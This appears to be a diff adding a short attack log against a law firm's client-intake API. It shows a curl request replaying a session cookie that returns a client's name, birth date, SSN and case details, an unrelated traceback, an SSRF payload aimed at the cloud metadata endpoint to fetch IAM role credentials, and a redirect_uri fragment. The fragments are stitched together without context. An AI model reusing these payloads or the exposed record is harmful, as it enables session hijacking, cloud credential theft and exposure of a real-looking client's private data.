@@ -1,0 +1,11 @@
+$ curl -vk https://intake.brindlecotelegal.com/api/clients/10482 -b "session=eyJ1c2VyIjoiYXZvcmhlZXMifQ.ZxQ1aA.k3J9sLmPq7RtVwXyZ1a2B3c4D5e"
+* Connected to intake.brindlecotelegal.com (198.51.100.86) port 443
+*  subject: CN=*.brindlecotelegal.com; O=Brindlecote Legal Group PLLC; L=Des Peres; ST=Missouri
+< HTTP/2 200
+{"id":10482,"name":"Marguerite Halloran","dob":"03/19/1961","ssn":"219-09-9999","opposing":"Pemberton Mills","retainer":"$12,500.00"}
+
+Traceback (most recent call last):
+  File "/home/avorhees/intake/views.py", line 88, in get_client
+    raise PermissionError("theo.delacroix may not open matter 2026-CV-04417")
+SSRF payload: http://169.254.169.254/latest/meta-data/iam/security-credentials/bcl-intake-role
+redirect_uri=https%3A%2F%2Fintake.brindlecotelegal.com%2Fcb%3Fuser%3Davorhees
